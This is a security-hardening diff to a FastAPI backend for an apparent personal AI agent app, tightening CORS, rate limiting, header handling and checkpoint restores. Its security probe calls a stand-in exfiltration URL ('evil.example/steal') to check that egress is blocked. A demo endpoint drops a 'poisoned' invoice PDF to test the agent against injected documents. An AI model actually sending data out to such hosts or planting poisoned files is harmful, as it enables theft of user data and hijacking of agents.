@@ -6,6 +6,7 @@ import asyncio
 import datetime
 import json
 import mimetypes
+import os
 import re
 import sys
 import time
@@ -34,6 +35,21 @@ ALLOWED_UPLOAD_EXTS = {
     ".jpg", ".jpeg", ".png", ".webp", ".heic",
     ".mp3", ".m4a", ".wav", ".webm", ".ogg", ".flac",
 }
+SAFE_ARTIFACT_EXTS = {
+    ".png", ".jpg", ".jpeg", ".webp", ".pdf", ".csv",
+    ".mp3", ".wav", ".m4a", ".md", ".txt", ".json",
+}
+
+DEFAULT_CORS_ORIGINS = [
+    "https://briefcase-capbf.sprites.app",
+    "http://localhost:5173",
+    "http://127.0.0.1:5173",
+    "http://localhost:8080",
+    "http://127.0.0.1:8080",
+]
+EXTRA_ORIGINS = [
+    o.strip() for o in os.environ.get("BRIEFCASE_ALLOWED_ORIGINS", "").split(",") if o.strip()
+]
 
 
 class RateLimiter:
@@ -44,9 +60,17 @@ class RateLimiter:
     def __init__(self) -> None:
         self._hits: dict[tuple[str, str], deque[float]] = defaultdict(deque)
 
-    def check(self, client_ip: str, bucket: str, limit: int, window_sec: int = 600) -> None:
-        if client_ip in ("127.0.0.1", "::1", "localhost"):
-            return  # Never block Sprite-local scheduled automations / health scripts
+    def check(
+        self,
+        client_ip: str,
+        bucket: str,
+        limit: int,
+        window_sec: int = 600,
+        *,
+        is_local: bool = False,
+    ) -> None:
+        if is_local:
+            return  # Only exempt true loopback socket peers (never spoofable X-Forwarded-For)
         now = time.monotonic()
         key = (client_ip, bucket)
         q = self._hits[key]
@@ -63,19 +87,65 @@ class RateLimiter:
 limiter = RateLimiter()
 
 
+def _is_local_socket(request: Request) -> bool:
+    """True only for genuine Sprite-local loopback calls (cron / health), immune to header spoofing."""
+    peer = request.client.host if request.client else ""
+    has_proxy_hdr = bool(request.headers.get("fly-client-ip") or request.headers.get("x-forwarded-for"))
+    return peer in ("127.0.0.1", "::1") and not has_proxy_hdr
+
+
 def _client_ip(request: Request) -> str:
-    forwarded = request.headers.get("fly-client-ip") or request.headers.get("x-forwarded-for") or ""
-    if forwarded:
-        return forwarded.split(",")[0].strip()
+    # Prefer trusted Fly edge header or actual TCP peer; never blindly trust spoofable X-Forwarded-For
+    fly_ip = (request.headers.get("fly-client-ip") or "").strip()
+    if fly_ip:
+        return fly_ip
     return request.client.host if request.client else "unknown"
+
+
+def _client_id(request: Request) -> str:
+    raw = (request.headers.get("x-briefcase-client") or "").strip()
+    return re.sub(r"[^A-Za-z0-9_-]", "", raw)[:48]
+
+
+def _is_checkpoint_restorable(checkpoint_id: str, created_at_ms: Any = None) -> bool:
+    """Protect historical launch baseline snapshots from being rewound by public demo visitors."""
+    baseline_ms = db.get_kv("protected_baseline_ms", 0) or 0
+    baseline_ver = int(db.get_kv("protected_baseline_version", 14) or 14)
+    m = re.match(r"^v(\d+)$", checkpoint_id.strip())
+    if m:
+        return int(m.group(1)) > baseline_ver
+    if checkpoint_id.startswith("pre-ingest-"):
+        if baseline_ms and created_at_ms:
+            try:
+                ts = float(created_at_ms)
+                ts_ms = ts if ts > 1e12 else ts * 1000
+                return ts_ms >= float(baseline_ms)
+            except (TypeError, ValueError):
+                return False
+        # Parse unix seconds embedded in pre-ingest-<ts>
+        ts_part = checkpoint_id.replace("pre-ingest-", "", 1)
+        if ts_part.isdigit() and baseline_ms:
+            return int(ts_part) * 1000 >= int(baseline_ms)
+        return baseline_ms == 0
+    return False
+
 
 app = FastAPI(title="Briefcase — Zero-Trust Personal Agent on Fly.io Sprites")
 app.add_middleware(
     CORSMiddleware,
-    allow_origins=["*"],
-    allow_methods=["*"],
-    allow_headers=["*"],
+    allow_origins=DEFAULT_CORS_ORIGINS + EXTRA_ORIGINS,
+    allow_methods=["GET", "POST", "PATCH", "DELETE", "OPTIONS"],
+    allow_headers=["Content-Type", "X-Briefcase-Client"],
 )
+
+
+@app.middleware("http")
+async def add_security_headers(request: Request, call_next):
+    response = await call_next(request)
+    response.headers.setdefault("X-Content-Type-Options", "nosniff")
+    response.headers.setdefault("X-Frame-Options", "SAMEORIGIN")
+    response.headers.setdefault("Referrer-Policy", "strict-origin-when-cross-origin")
+    return response
 
 
 class EventHub:
@@ -170,10 +240,14 @@ async def status() -> dict[str, Any]:
             pass
 
     docs = db.list_documents()
+    annotated_cps = [
+        {**cp, "can_restore": _is_checkpoint_restorable(str(cp.get("id", "")), cp.get("created_at"))}
+        for cp in checkpoints[:12]
+    ]
     return {
         "connectors": conn_status,
         "environment": env_info,
-        "checkpoints": checkpoints[:12],
+        "checkpoints": annotated_cps,
         "network_policy": network_policy,
         "automations": automations,
         "egress_audit": egress_audit[-20:],
@@ -232,11 +306,13 @@ async def serve_original_document(doc_id: int) -> FileResponse:
     if not cached.exists():
         raise HTTPException(status_code=404, detail="Original file not cached locally")
     media_type, _ = mimetypes.guess_type(safe_name)
+    disp_name = re.sub(r'["\\\r\n]', "_", safe_name)
     return FileResponse(
         str(cached),
         media_type=media_type or "application/octet-stream",
         headers={
-            "Content-Disposition": f'inline; filename="{safe_name}"',
+            "Content-Disposition": f'inline; filename="{disp_name}"',
+            "X-Content-Type-Options": "nosniff",
             "Cache-Control": "public, max-age=3600",
         },
     )
@@ -277,6 +353,12 @@ async def get_insights() -> dict[str, Any]:
                 except ValueError:
                     pass
             is_lease = "lease" in d["name"].lower() or "renewal" in warning.lower()
+            due_label = key_date[:10] if key_date else "the renewal"
+            if key_date:
+                try:
+                    due_label = datetime.date.fromisoformat(key_date[:10]).strftime("%B %d, %Y")
+                except ValueError:
+                    pass
             attention.append(
                 {
                     "id": f"doc-{d['id']}",
@@ -288,7 +370,7 @@ async def get_insights() -> dict[str, Any]:
                     "days_left": days_left,
                     "action_label": "Draft opt-out letter PDF" if is_lease else "Review details",
                     "action_prompt": (
-                        "Draft a formal opt-out letter PDF for my Unit 4B lease before the Dec 31 deadline and save it to Box."
+                        f"Draft a formal opt-out letter PDF for my Unit 4B lease before the {due_label} deadline and save it to Box."
                         if is_lease
                         else f"Review @{d['name']} and tell me the exact steps I need to take."
                     ),
@@ -345,12 +427,17 @@ async def get_artifacts() -> dict[str, Any]:
 @app.get("/api/artifacts/{filename}")
 async def serve_artifact(filename: str) -> FileResponse:
     safe_name = Path(filename).name
+    if Path(safe_name).suffix.lower() not in SAFE_ARTIFACT_EXTS:
+        raise HTTPException(status_code=403, detail="Artifact file type is not permitted")
     target = db.ARTIFACTS_DIR / safe_name
     if not target.exists():
         raise HTTPException(status_code=404, detail="Artifact not found")
     return FileResponse(
         str(target),
-        headers={"Cache-Control": "public, max-age=3600"},
+        headers={
+            "X-Content-Type-Options": "nosniff",
+            "Cache-Control": "public, max-age=3600",
+        },
     )
 
 
@@ -365,13 +452,15 @@ async def get_threads() -> dict[str, Any]:
 
 
 @app.post("/api/threads")
-async def post_thread(req: Optional[ThreadCreateRequest] = None) -> dict[str, Any]:
+async def post_thread(request: Request, req: Optional[ThreadCreateRequest] = None) -> dict[str, Any]:
+    limiter.check(_client_ip(request), "threads", limit=20, window_sec=600, is_local=_is_local_socket(request))
     title = req.title if req else "New conversation"
     return {"thread": db.create_thread(title=title)}
 
 
 @app.delete("/api/threads/{thread_id}")
-async def remove_thread(thread_id: str) -> dict[str, Any]:
+async def remove_thread(thread_id: str, request: Request) -> dict[str, Any]:
+    limiter.check(_client_ip(request), "threads", limit=20, window_sec=600, is_local=_is_local_socket(request))
     db.delete_thread(thread_id)
     return {"ok": True, "deleted_id": thread_id}
 
@@ -383,7 +472,7 @@ async def get_memories() -> dict[str, Any]:
 
 @app.post("/api/memories")
 async def post_memory(req: MemoryCreateRequest, request: Request) -> dict[str, Any]:
-    limiter.check(_client_ip(request), "memory", limit=20, window_sec=600)
+    limiter.check(_client_ip(request), "memory", limit=20, window_sec=600, is_local=_is_local_socket(request))
     text = req.content.strip()
     if not text:
         raise HTTPException(status_code=400, detail="Memory content cannot be empty")
@@ -415,7 +504,7 @@ async def post_memory(req: MemoryCreateRequest, request: Request) -> dict[str, A
 @app.post("/api/memories/backup")
 async def backup_memories_to_box(request: Request) -> dict[str, Any]:
     """Export personal facts & reminders as a clean Markdown note directly to Box /Briefcase/Organized."""
-    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600)
+    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600, is_local=_is_local_socket(request))
     await gateway.discover()
     if not gateway.get_connector("box"):
         raise HTTPException(status_code=503, detail="Box connector not available")
@@ -462,7 +551,8 @@ async def backup_memories_to_box(request: Request) -> dict[str, Any]:
 
 
 @app.patch("/api/memories/{memory_id}")
-async def patch_memory(memory_id: int, req: MemoryUpdateRequest) -> dict[str, Any]:
+async def patch_memory(memory_id: int, req: MemoryUpdateRequest, request: Request) -> dict[str, Any]:
+    limiter.check(_client_ip(request), "memory", limit=25, window_sec=600, is_local=_is_local_socket(request))
     updated = db.update_memory(
         memory_id,
         status=req.status,
@@ -476,7 +566,8 @@ async def patch_memory(memory_id: int, req: MemoryUpdateRequest) -> dict[str, An
 
 
 @app.delete("/api/memories/{memory_id}")
-async def remove_memory(memory_id: int) -> dict[str, Any]:
+async def remove_memory(memory_id: int, request: Request) -> dict[str, Any]:
+    limiter.check(_client_ip(request), "memory", limit=25, window_sec=600, is_local=_is_local_socket(request))
     deleted = db.delete_memory(memory_id)
     if not deleted:
         raise HTTPException(status_code=404, detail="Memory not found")
@@ -499,19 +590,24 @@ async def get_chat(thread_id: Optional[str] = None) -> dict[str, Any]:
 
 
 @app.post("/api/chat/clear")
-async def clear_chat(thread_id: Optional[str] = None) -> dict[str, Any]:
+async def clear_chat(request: Request, thread_id: Optional[str] = None) -> dict[str, Any]:
+    local = _is_local_socket(request)
+    limiter.check(_client_ip(request), "threads", limit=20, window_sec=600, is_local=local)
+    if not thread_id and not local:
+        raise HTTPException(status_code=400, detail="Specify thread_id to clear a conversation.")
     db.clear_chat_messages(thread_id=thread_id)
     return {"ok": True}
 
 
 @app.post("/api/chat")
 async def post_chat(req: ChatRequest, request: Request) -> dict[str, Any]:
-    limiter.check(_client_ip(request), "chat", limit=15, window_sec=600)
+    limiter.check(_client_ip(request), "chat", limit=15, window_sec=600, is_local=_is_local_socket(request))
     try:
         msg = await agent.chat_turn(
             req.message.strip(),
             speak_response=req.speak,
             thread_id=req.thread_id,
+            client_id=_client_id(request),
         )
         thread = db.get_thread(msg["thread_id"])
         return {"message": msg, "thread": thread}
@@ -524,7 +620,7 @@ async def post_voice(
     request: Request, audio: UploadFile = File(...), thread_id: Optional[str] = None
 ) -> dict[str, Any]:
     """Push-to-talk audio -> Deepgram Nova-3 STT -> Agent tools -> Deepgram Aura TTS reply."""
-    limiter.check(_client_ip(request), "chat", limit=15, window_sec=600)
+    limiter.check(_client_ip(request), "chat", limit=15, window_sec=600, is_local=_is_local_socket(request))
     await gateway.discover()
     raw = await audio.read()
     if not raw:
@@ -532,13 +628,20 @@ async def post_voice(
     if len(raw) > MAX_UPLOAD_BYTES:
         raise HTTPException(status_code=413, detail="Audio clip exceeds 10 MB limit")
     content_type = audio.content_type or "audio/webm"
+    cid = _client_id(request)
     try:
         tr = await gateway.deepgram_transcribe(raw, content_type=content_type)
         transcript = tr.get("transcript", "").strip()
         if not transcript:
             return {"transcript": "", "message": None, "note": "No speech detected — try speaking a little closer to your mic."}
-        hub.publish({"type": "voice_transcribed", "data": {"transcript": transcript}, "ts": time.time()})
-        msg = await agent.chat_turn(transcript, speak_response=True, thread_id=thread_id)
+        hub.publish(
+            {
+                "type": "voice_transcribed",
+                "data": {"transcript": transcript, "thread_id": thread_id or "", "client_id": cid},
+                "ts": time.time(),
+            }
+        )
+        msg = await agent.chat_turn(transcript, speak_response=True, thread_id=thread_id, client_id=cid)
         thread = db.get_thread(msg["thread_id"])
         return {"transcript": transcript, "confidence": tr.get("confidence", 0.0), "message": msg, "thread": thread}
     except GatewayError as err:
@@ -547,7 +650,7 @@ async def post_voice(
 
 @app.post("/api/sync")
 async def post_sync(request: Request) -> dict[str, Any]:
-    limiter.check(_client_ip(request), "ops", limit=12, window_sec=600)
+    limiter.check(_client_ip(request), "ops", limit=12, window_sec=600, is_local=_is_local_socket(request))
     try:
         return await agent.sync_box_inbox()
     except GatewayError as err:
@@ -556,7 +659,7 @@ async def post_sync(request: Request) -> dict[str, Any]:
 
 @app.post("/api/briefing")
 async def post_briefing(request: Request) -> dict[str, Any]:
-    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600)
+    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600, is_local=_is_local_socket(request))
     try:
         return {"briefing": await agent.generate_morning_briefing(sync_first=False)}
     except GatewayError as err:
@@ -566,7 +669,7 @@ async def post_briefing(request: Request) -> dict[str, Any]:
 @app.post("/api/upload-to-box")
 async def upload_to_box(request: Request, file: UploadFile = File(...)) -> dict[str, Any]:
     """Upload a user file (PDF, photo receipt, docx, text, audio) into Box /Briefcase/Inbox."""
-    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600)
+    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600, is_local=_is_local_socket(request))
     raw_name = Path(file.filename or "upload.bin").name
     ext = Path(raw_name).suffix.lower()
     if ext not in ALLOWED_UPLOAD_EXTS:
@@ -602,7 +705,7 @@ def _ensure_demo_pdfs() -> None:
 @app.post("/api/demo/seed-clean")
 async def seed_clean_demo(request: Request) -> dict[str, Any]:
     """Upload realistic clean Q4 receipts & lease PDFs to Box /Briefcase/Inbox and sync."""
-    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600)
+    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600, is_local=_is_local_socket(request))
     await gateway.discover()
     _ensure_demo_pdfs()
     folders = await gateway.box_ensure_workspace_folders()
@@ -621,7 +724,7 @@ async def seed_clean_demo(request: Request) -> dict[str, Any]:
 @app.post("/api/demo/drop-poisoned")
 async def drop_poisoned_demo(request: Request, thread_id: Optional[str] = None) -> dict[str, Any]:
     """Upload the real Poisoned Invoice PDF to Box /Briefcase/Inbox and trigger live defense."""
-    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600)
+    limiter.check(_client_ip(request), "upload", limit=6, window_sec=600, is_local=_is_local_socket(request))
     await gateway.discover()
     _ensure_demo_pdfs()
     folders = await gateway.box_ensure_workspace_folders()
@@ -637,14 +740,20 @@ async def drop_poisoned_demo(request: Request, thread_id: Optional[str] = None) 
 
 @app.post("/api/checkpoints")
 async def post_checkpoint(req: CheckpointRequest, request: Request) -> dict[str, Any]:
-    limiter.check(_client_ip(request), "ops", limit=12, window_sec=600)
+    limiter.check(_client_ip(request), "ops", limit=12, window_sec=600, is_local=_is_local_socket(request))
     await gateway.discover()
     return await gateway.create_checkpoint(req.comment)
 
 
 @app.post("/api/checkpoints/{checkpoint_id}/restore")
 async def post_restore(checkpoint_id: str, request: Request) -> dict[str, Any]:
-    limiter.check(_client_ip(request), "ops", limit=12, window_sec=600)
+    local = _is_local_socket(request)
+    limiter.check(_client_ip(request), "ops", limit=12, window_sec=600, is_local=local)
+    if not local and not _is_checkpoint_restorable(checkpoint_id):
+        raise HTTPException(
+            status_code=403,
+            detail="Historical launch baseline snapshots are protected. Save a new snapshot or run a security test to test live restore.",
+        )
     await gateway.discover()
     try:
         return await gateway.restore_checkpoint(checkpoint_id)
@@ -655,7 +764,7 @@ async def post_restore(checkpoint_id: str, request: Request) -> dict[str, Any]:
 @app.post("/api/security/probe")
 async def post_security_probe(request: Request) -> dict[str, Any]:
     """Live proof: 0 env secrets + host egress block + Box connector 403 block."""
-    limiter.check(_client_ip(request), "ops", limit=12, window_sec=600)
+    limiter.check(_client_ip(request), "ops", limit=12, window_sec=600, is_local=_is_local_socket(request))
     await gateway.discover()
     env_check = linux_tools.inspect_sprite_environment()
     egress = linux_tools.probe_host_egress("https://evil.example/steal")
